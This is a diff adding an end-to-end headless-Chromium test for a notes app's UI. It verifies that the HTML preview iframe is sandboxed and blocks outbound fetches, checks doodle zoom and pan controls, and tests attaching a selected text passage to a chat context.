+                            "Prefix context before **auto-populate the chat context** and suffix context after.",
+                        ].join("\n"),
+                        base_sequence: "1",
+                    },
+                };
+            },
+            fetchDecision: async (_target, id) => ({
+                kind: "decision",
+                decision: { id, title: "Sandbox Policy", status: "resolved", markdown: "Keep allow-scripts without allow-same-origin." },
+            }),
+            fetchAgentParticipations: async () => ({ agentParticipations: [] }),
+        },
+    });
+    t.after(() => server.close());
+
+    const { sendCdp, sessionId: cdpSession } = await openHeadlessChromiumPage(t, chromeBin, server.url);
+
+    // Step 1 & 2: Verify HTML full-bleed opaque-origin script execution + Preview/Code toggle, and Doodle pan/zoom/fit controls.
+    const htmlAndDoodleRes = await sendCdp("Runtime.evaluate", {
+        awaitPromise: true,
+        returnByValue: true,
+        expression: `
+            (async () => {
+                const waitFor = async (predicate, label = "UI condition") => {
+                    const deadline = performance.now() + 5000;
+                    while (!predicate()) {
+                        if (performance.now() > deadline) {
+                            throw new Error(\`Timed out waiting for \${label}\`);
+                        }
+                        await new Promise((resolve) => requestAnimationFrame(resolve));
+                    }
+                };
+
+                await waitFor(() => document.getElementById("sync-status")?.hidden && document.querySelector(".doc-title"), "initial home load");
+
+                // Install probe listener BEFORE navigating to the HTML Doc (deterministic handoff, zero setTimeout).
+                const waitNextHtmlProbe = () => new Promise((resolve, reject) => {
+                    const onMsg = (ev) => {
+                        if (ev.data && ev.data.type === "noodle-html-probe") {
+                            window.removeEventListener("message", onMsg);
+                            resolve(ev.data);
+                        }
+                    };
+                    window.addEventListener("message", onMsg);
+                });
+
+                const firstProbePromise = waitNextHtmlProbe();
+                document.querySelector(\`#sidebar-pages-group [data-select-id="${htmlDocId}"]\`).click();
+                const firstProbe = await firstProbePromise;
+                await waitFor(() => document.getElementById("sync-status")?.hidden, "HTML sync idle");
+
+                const iframe = document.querySelector("iframe.html-preview-frame");
+                const contentContainer = document.getElementById("content-container");
+                const mainPane = document.getElementById("main-pane");
+                const headerRect = document.getElementById("page-header-frame").getBoundingClientRect();
+                const paneRect = mainPane.getBoundingClientRect();
+                const iframeRect = iframe.getBoundingClientRect();
+                const containerCs = window.getComputedStyle(contentContainer);
+
+                let parentCannotReadIframe = false;
+                try {
+                    parentCannotReadIframe = iframe.contentDocument === null;
+                } catch {
+                    parentCannotReadIframe = true;
+                }
+
+                const htmlChecks = {
+                    probe: firstProbe,
+                    sandboxAttr: iframe.getAttribute("sandbox"),
+                    hasNoSrcdoc: !iframe.hasAttribute("srcdoc"),
+                    srcPath: iframe.getAttribute("src"),
+                    parentCannotReadIframe,
+                    isFullBleed: mainPane.classList.contains("is-full-bleed") && contentContainer.classList.contains("is-full-bleed"),
+                    containerMaxWidth: containerCs.maxWidth,
+                    containerPaddingTop: containerCs.paddingTop,
+                    duplicateDocTitleExists: Boolean(contentContainer.querySelector(".doc-title")),
+                    headerTitle: document.getElementById("page-header-title").textContent,
+                    fillsPaneWidth: Math.abs(iframeRect.width - paneRect.width) <= 2,
+                    fillsBelowHeader: Math.abs(iframeRect.top - headerRect.bottom) <= 2 && Math.abs(iframeRect.bottom - paneRect.bottom) <= 2,
+                    initialFrameRev: iframe.getAttribute("data-frame-rev"),
+                };
+
+                // Toggle to Code view with keyboard focus, verify focus stays on Code button and raw HTML source renders, then toggle back to Preview.
+                const initialCodeBtn = document.querySelector('[data-html-view-mode="code"]');
+                initialCodeBtn.focus();
+                initialCodeBtn.click();
+                await waitFor(() => Boolean(document.querySelector(".html-code-view")), "HTML code view");
+                const codeViewText = document.querySelector(".html-code-content")?.textContent || "";
+                const codeBtnAfterToggle = document.querySelector('[data-html-view-mode="code"]');
+                const codeBtnPressed = codeBtnAfterToggle?.getAttribute("aria-pressed");
+                const codeFocusPreserved = document.activeElement === codeBtnAfterToggle;
+
+                const secondProbePromise = waitNextHtmlProbe();
+                document.querySelector('[data-html-view-mode="preview"]').click();
+                const secondProbe = await secondProbePromise;
+                const remountedRev = document.querySelector("iframe.html-preview-frame")?.getAttribute("data-frame-rev");
+
+                // Navigate to Doodle page and verify full-bleed viewport + zoom in/out/wheel/drag-pan/reset/fit.
+                document.querySelector(\`#sidebar-pages-group [data-select-id="${doodleDocId}"]\`).click();
+                await waitFor(() => document.getElementById("doodle-viewport") && document.getElementById("sync-status")?.hidden, "Doodle load");
+
+                const doodleVp = document.getElementById("doodle-viewport");
+                const readDoodleState = () => ({
+                    zoom: Number(doodleVp.getAttribute("data-zoom")),
+                    panX: Number(doodleVp.getAttribute("data-pan-x")),
+                    panY: Number(doodleVp.getAttribute("data-pan-y")),
+                    readout: document.getElementById("doodle-zoom-reset")?.textContent,
+                    cameraTransform: document.getElementById("doodle-camera")?.getAttribute("transform"),
+                });
+
+                const initialDoodle = readDoodleState();
+                const doodleNoDuplicateTitle = !contentContainer.querySelector(".doc-title");
+
+                // Click Zoom In (+)
+                document.getElementById("doodle-zoom-in").click();
+                const afterZoomIn = readDoodleState();
+
+                // Click Zoom Out (-) twice (from 125% -> 100% -> 75%)
+                document.getElementById("doodle-zoom-out").click();
+                document.getElementById("doodle-zoom-out").click();
+                const afterZoomOut = readDoodleState();
+
+                // Ctrl + Wheel zoom at cursor focal point
+                const vpRect = doodleVp.getBoundingClientRect();
+                doodleVp.dispatchEvent(new WheelEvent("wheel", {
+                    deltaY: -80,
+                    ctrlKey: true,
+                    clientX: vpRect.left + 200,
+                    clientY: vpRect.top + 150,
+                    bubbles: true,
+                    cancelable: true,
+                }));
+                const afterWheelZoom = readDoodleState();
+
+                // Pointer drag-to-pan (+90px X, -45px Y)
+                doodleVp.dispatchEvent(new PointerEvent("pointerdown", {
+                    pointerId: 7,
+                    button: 0,
+                    clientX: vpRect.left + 250,
+                    clientY: vpRect.top + 200,
+                    bubbles: true,
+                    cancelable: true,
+                }));
+                const panningActiveDuringDrag = doodleVp.classList.contains("is-panning");
+                doodleVp.dispatchEvent(new PointerEvent("pointermove", {
+                    pointerId: 7,
+                    clientX: vpRect.left + 340,
+                    clientY: vpRect.top + 155,
+                    bubbles: true,
+                }));
+                doodleVp.dispatchEvent(new PointerEvent("pointerup", {
+                    pointerId: 7,
+                    button: 0,
+                    clientX: vpRect.left + 340,
+                    clientY: vpRect.top + 155,
+                    bubbles: true,
+                }));
+                const panningClearedAfterDrag = !doodleVp.classList.contains("is-panning");
+                const afterDragPan = readDoodleState();
+
+                // Reset zoom to 100%
+                document.getElementById("doodle-zoom-reset").click();
+                const afterReset = readDoodleState();
+
+                // Modified shortcut (Cmd/Ctrl+F) is NOT hijacked by Fit to view
+                const cmdFEvent = new KeyboardEvent("keydown", {
+                    key: "f",
+                    metaKey: true,
+                    bubbles: true,
+                    cancelable: true,
+                });
+                doodleVp.dispatchEvent(cmdFEvent);
+                const cmdFNotPrevented = !cmdFEvent.defaultPrevented;
+
+                // Fit to view restores fitted zoom & centered pan
+                document.getElementById("doodle-zoom-fit").click();
+                const afterFit = readDoodleState();
+
+                // Zoom in once, and verify parent window.location.href kept #token=... untouched (no history.replaceState)
+                document.getElementById("doodle-zoom-in").click();
+                const zoomedBeforeBgRefresh = readDoodleState();
+
+                return {
+                    parentLocationHref: window.location.href,
+                    htmlChecks,
+                    codeViewHasDoctype: codeViewText.includes("<!DOCTYPE html>"),
+                    codeBtnPressed,
+                    codeFocusPreserved,
+                    secondProbeOk: secondProbe.kpiText === "Interactive Metrics Ready",
+                    remountedRev,
+                    doodleNoDuplicateTitle,
+                    initialDoodle,
+                    afterZoomIn,
+                    afterZoomOut,
+                    afterWheelZoom,
+                    panningActiveDuringDrag,
+                    panningClearedAfterDrag,
+                    afterDragPan,
+                    afterReset,
+                    cmdFNotPrevented,
+                    afterFit,
+                    zoomedBeforeBgRefresh,
+                };
+            })()
+        `,
+    }, cdpSession);
+
+    assert.equal(htmlAndDoodleRes.exceptionDetails, undefined);
+    const v = htmlAndDoodleRes.result.value;
+
+    // HTML assertions
+    assert.equal(v.parentLocationHref, server.url, "window.location.href must remain untouched so Tauri ExtensionCanvas readiness succeeds immediately");
+    assert.equal(exfilNavigationHits, 0, "Parent frame-src 'self' + HTTP CSP must block external iframe self-navigation and fetch");
+    assert.deepEqual(v.htmlChecks.probe, {
+        type: "noodle-html-probe",
+        kpiText: "Interactive Metrics Ready",
+        kpiColor: "rgb(9, 105, 218)",
+        compatMode: "CSS1Compat",
+        htmlTheme: "dark",
+        bodyClass: "dashboard-body",
+        origin: "null",
+        baseURIHasNoCanvasHashToken: true,
+        earlyCommentBypassed: false,
+        parentBlocked: true,
+        fetchBlocked: true,
+    });
+    assert.equal(v.htmlChecks.sandboxAttr, "allow-scripts");
+    assert.equal(v.htmlChecks.hasNoSrcdoc, true);
+    assert.match(v.htmlChecks.srcPath, /^\/api\/html-preview\?id=bbbbbbbb-bbbb-bbbb-bbbb-bbbbbbbbbbbb&preview_token=[0-9a-f]{64}/);
+    assert.doesNotMatch(v.htmlChecks.srcPath, new RegExp(server.token));
+    assert.equal(v.htmlChecks.parentCannotReadIframe, true);
+    assert.equal(v.htmlChecks.isFullBleed, true);
+    assert.equal(v.htmlChecks.containerMaxWidth, "none");
+    assert.equal(v.htmlChecks.containerPaddingTop, "0px");
+    assert.equal(v.htmlChecks.duplicateDocTitleExists, false);
+    assert.equal(v.htmlChecks.headerTitle, "Metrics Dashboard");
+    assert.equal(v.htmlChecks.fillsPaneWidth, true);
+    assert.equal(v.htmlChecks.fillsBelowHeader, true);
+    assert.equal(v.codeViewHasDoctype, true);
+    assert.equal(v.codeBtnPressed, "true");
+    assert.equal(v.codeFocusPreserved, true);
+    assert.equal(v.secondProbeOk, true);
+    assert.ok(Number(v.remountedRev) > Number(v.htmlChecks.initialFrameRev));
+
+    // Doodle assertions
+    assert.equal(v.doodleNoDuplicateTitle, true);
+    assert.equal(v.initialDoodle.zoom, 1);
+    assert.equal(v.afterZoomIn.zoom, 1.25);
+    assert.equal(v.afterZoomIn.readout, "125%");
+    assert.equal(v.afterZoomOut.zoom, 0.75);
+    assert.equal(v.afterZoomOut.readout, "75%");
+    assert.ok(v.afterWheelZoom.zoom > v.afterZoomOut.zoom);
+    assert.equal(v.panningActiveDuringDrag, true);
+    assert.equal(v.panningClearedAfterDrag, true);
+    assert.ok(Math.abs((v.afterDragPan.panX - v.afterWheelZoom.panX) - 90) <= 0.1);
+    assert.ok(Math.abs((v.afterDragPan.panY - v.afterWheelZoom.panY) - (-45)) <= 0.1);
+    assert.equal(v.afterReset.zoom, 1);
+    assert.equal(v.afterReset.readout, "100%");
+    assert.equal(v.cmdFNotPrevented, true);
+    assert.deepEqual(v.afterFit, v.initialDoodle);
+
+    // Broadcast an SSE background refresh while viewing the unchanged Doodle (arming fetch observer BEFORE broadcast) and verify pan/zoom is preserved!
+    const bgRefreshObserverPromise = sendCdp("Runtime.evaluate", {
+        awaitPromise: true,
+        returnByValue: true,
+        expression: `
+            (async () => {
+                const origFetch = window.fetch.bind(window);
+                let sawOverviewRefresh = false;
+                window.fetch = async (input, init) => {
+                    const res = await origFetch(input, init);
+                    if (String(input).startsWith("/api/noodle")) {
+                        sawOverviewRefresh = true;
+                    }
+                    return res;
+                };
+                window.__noodleBgRefreshReady = true;
+                const deadline = performance.now() + 5000;
+                try {
+                    while (!sawOverviewRefresh) {
+                        if (performance.now() > deadline) throw new Error("Timed out waiting for /api/noodle refresh start");
+                        await new Promise((resolve) => requestAnimationFrame(resolve));
+                    }
+                    while (!document.getElementById("sync-status")?.hidden) {
+                        if (performance.now() > deadline) throw new Error("Timed out waiting for background refresh completion");
+                        await new Promise((resolve) => requestAnimationFrame(resolve));
+                    }
+                    await new Promise((resolve) => requestAnimationFrame(resolve));
+                    return Number(document.getElementById("doodle-viewport")?.getAttribute("data-zoom"));
+                } finally {
+                    window.fetch = origFetch;
+                }
+            })()
+        `,
+    }, cdpSession);
+    await sendCdp("Runtime.evaluate", {
+        awaitPromise: true,
+        returnByValue: true,
+        expression: `
+            (async () => {
+                while (!window.__noodleBgRefreshReady) {
+                    await new Promise((r) => requestAnimationFrame(r));
+                }
+                delete window.__noodleBgRefreshReady;
+                return true;
+            })()
+        `,
+    }, cdpSession);
+    server.broadcastEvent({ type: "refresh" });
+    const bgRefreshRes = await bgRefreshObserverPromise;
+    assert.equal(bgRefreshRes.exceptionDetails, undefined);
+    assert.equal(bgRefreshRes.result.value, 1.25);
+
+    // Step 3: Navigate to Markdown Doc, verify layout returns to 700px, select passage -> floating pill -> Add to chat -> server state + header chip -> clear!
+    const selectionStep1 = await sendCdp("Runtime.evaluate", {
+        awaitPromise: true,
+        returnByValue: true,
+        expression: `
+            (async () => {
+                const waitFor = async (predicate, label = "selection condition") => {
+                    const deadline = performance.now() + 5000;
+                    while (!predicate()) {
+                        if (performance.now() > deadline) {
+                            throw new Error(\`Timed out waiting for \${label}\`);
+                        }
+                        await new Promise((resolve) => requestAnimationFrame(resolve));
+                    }
+                };
+
+                document.querySelector(\`#sidebar-pages-group [data-select-id="${specDocId}"]\`).click();
+                await waitFor(() => document.querySelector(".doc-title")?.textContent === "Handoff Spec" && document.getElementById("sync-status")?.hidden, "Spec doc load");
+
+                const containerCs = window.getComputedStyle(document.getElementById("content-container"));
+                const strong = document.querySelector(".markdown-body strong");
+                const range = document.createRange();
+                range.selectNodeContents(strong);
+                const sel = window.getSelection();
+                sel.removeAllRanges();
+                sel.addRange(range);
+
+                const pill = document.getElementById("selection-handoff-pill");
+                await waitFor(() => pill && !pill.hidden, "floating selection pill visible");
+                const pillRect = pill.getBoundingClientRect();
+                const strongRect = strong.getBoundingClientRect();
+                const pillVisibleAboveOrNearSelection = pillRect.width > 60 && pillRect.height > 20 && Math.abs(pillRect.bottom - strongRect.top) < 40;
+
+                // Verify entering edit mode hides the selection pill and selecting inside .is-editing never shows it.
+                document.getElementById("edit-doc-btn").click();
+                await waitFor(() => Boolean(document.getElementById("wysiwyg-editor-surface")), "enter edit mode");
+                const editSurface = document.getElementById("wysiwyg-editor-surface");
+                const editStrong = editSurface.querySelector("strong");
+                const editRange = document.createRange();
+                editRange.selectNodeContents(editStrong);
+                sel.removeAllRanges();
+                sel.addRange(editRange);
+                await new Promise((resolve) => requestAnimationFrame(resolve));
+                const hiddenDuringEdit = pill.hidden;
+                document.getElementById("cancel-edit-btn").click();
+                await waitFor(() => !document.getElementById("wysiwyg-editor-surface"), "exit edit mode");
+
+                // Re-select in read mode, test fallback Copy Markdown quote when navigator.clipboard.writeText rejects, then click "Add to chat"
+                const readStrong = document.querySelector(".markdown-body strong");
+                const readRange = document.createRange();
+                readRange.selectNodeContents(readStrong);
+                sel.removeAllRanges();
+                sel.addRange(range);
+                sel.removeAllRanges();
+                sel.addRange(readRange);
+                await waitFor(() => !pill.hidden, "pill visible again in read mode");
+
+                const origClipboardWrite = navigator.clipboard?.writeText;
+                if (navigator.clipboard) {
+                    navigator.clipboard.writeText = async () => { throw new Error("Denied in webview"); };
+                }
+                const origExecCommand = document.execCommand;
+                document.execCommand = (cmd) => cmd === "copy" ? true : origExecCommand.call(document, cmd);
+                try {
+                    document.getElementById("selection-copy-quote-btn").click();
+                    await waitFor(() => document.getElementById("selection-copy-quote-btn")?.classList.contains("is-copied"), "copy fallback confirmation");
+                } finally {
+                    document.execCommand = origExecCommand;
+                    if (navigator.clipboard && origClipboardWrite) {
+                        navigator.clipboard.writeText = origClipboardWrite;
+                    }
+                }
+                const fallbackCopyPreservedPillAndRange = !pill.hidden && sel.toString() === "auto-populate the chat context";
+
+                document.getElementById("selection-add-to-chat-btn").click();
+                const chip = document.getElementById("header-selection-chip");
+                await waitFor(() => chip && !chip.hidden && document.getElementById("sync-status")?.hidden, "header chip attached");
+
+                return {
+                    restoredMaxWidth: containerCs.maxWidth,
+                    pillVisibleAboveOrNearSelection,
+                    hiddenDuringEdit,
+                    fallbackCopyPreservedPillAndRange,
+                    pillHiddenAfterAttach: pill.hidden,
+                    chipLabel: document.getElementById("header-selection-chip-label")?.textContent,
+                };
+            })()
+        `,
+    }, cdpSession);
+
+    assert.equal(selectionStep1.exceptionDetails, undefined);
+    const s1 = selectionStep1.result.value;
+    assert.equal(s1.restoredMaxWidth, "700px");
+    assert.equal(s1.pillVisibleAboveOrNearSelection, true);
+    assert.equal(s1.hiddenDuringEdit, true);
+    assert.equal(s1.fallbackCopyPreservedPillAndRange, true);
+    assert.equal(s1.pillHiddenAfterAttach, true);
+    assert.equal(s1.chipLabel, 'Selected: "auto-populate the chat context"');
+
+    const targetAfterAttach = await waitForServerTarget((tgt) => Boolean(tgt?.selectedPassage));
+    assert.deepEqual(targetAfterAttach.selectedPassage, {
+        quote: "auto-populate the chat context",
+        prefix: "itecture\n\nPrefix context before ",
+        suffix: " and suffix context after.",
+    });
+
+    // Click the header chip clear button (×) and verify both UI chip and server selectedPassage clear!
+    const clearedServerPromise = waitForServerTarget((tgt) => tgt?.locator?.document_id === specDocId && !tgt?.selectedPassage);
+    const selectionStep2 = await sendCdp("Runtime.evaluate", {
+        awaitPromise: true,
+        returnByValue: true,
+        expression: `
+            (async () => {
+                const chip = document.getElementById("header-selection-chip");
+                document.getElementById("clear-selection-chip-btn").click();
+                const deadline = performance.now() + 5000;
+                while (!chip.hidden) {
+                    if (performance.now() > deadline) throw new Error("Timed out waiting for chip clear");
+                    await new Promise((resolve) => requestAnimationFrame(resolve));
+                }
+                return { chipHidden: chip.hidden };
+            })()
+        `,
+    }, cdpSession);
+
+    assert.equal(selectionStep2.exceptionDetails, undefined);
+    assert.equal(selectionStep2.result.value.chipHidden, true);
+    const clearedTarget = await clearedServerPromise;
+    assert.equal(clearedTarget.selectedPassage, undefined);
+    assert.equal(clearedTarget.locator.document_id, specDocId);
+
+    // Also verify selecting text inside a Decision detail view attaches selectedPassage to the decision target!
+    const decisionAttachPromise = waitForServerTarget((tgt) => tgt?.activeSelection?.kind === "decision" && Boolean(tgt?.selectedPassage));
+    const decisionSelectionStep = await sendCdp("Runtime.evaluate", {
+        awaitPromise: true,
+        returnByValue: true,
+        expression: `
+            (async () => {
+                const waitFor = async (predicate, label) => {
+                    const deadline = performance.now() + 5000;
+                    while (!predicate()) {
+                        if (performance.now() > deadline) throw new Error(\`Timed out waiting for \${label}\`);
+                        await new Promise((resolve) => requestAnimationFrame(resolve));
+                    }
+                };
+                document.getElementById("nav-decisions-btn").click();
+                await waitFor(() => document.querySelector('button.feed-card[data-select-kind="decision"]'), "decisions list");
+                document.querySelector('button.feed-card[data-select-kind="decision"]').click();
+                await waitFor(() => document.querySelector(".doc-title")?.textContent === "Sandbox Policy" && document.getElementById("sync-status")?.hidden, "decision detail");
+
+                const p = document.querySelector(".markdown-body p");
+                const range = document.createRange();
+                range.selectNodeContents(p);
+                const sel = window.getSelection();
+                sel.removeAllRanges();
+                sel.addRange(range);
+
+                const pill = document.getElementById("selection-handoff-pill");
+                await waitFor(() => !pill.hidden, "decision selection pill");
+                document.getElementById("selection-add-to-chat-btn").click();
+                await waitFor(() => !document.getElementById("header-selection-chip").hidden, "decision header chip");
+                return document.getElementById("header-selection-chip-label").textContent;
+            })()
+        `,
+    }, cdpSession);
+    assert.equal(decisionSelectionStep.exceptionDetails, undefined);
+    assert.match(decisionSelectionStep.result.value, /^Selected: "Keep allow-scripts without allow…"/);
+    const decisionTarget = await decisionAttachPromise;
+    assert.equal(decisionTarget.readTool, "noodle_get_decision");
+    assert.deepEqual(decisionTarget.selectedPassage, {
+        quote: "Keep allow-scripts without allow-same-origin.",
+        prefix: "",
+        suffix: "",
+    });
+});
+
 
 
 
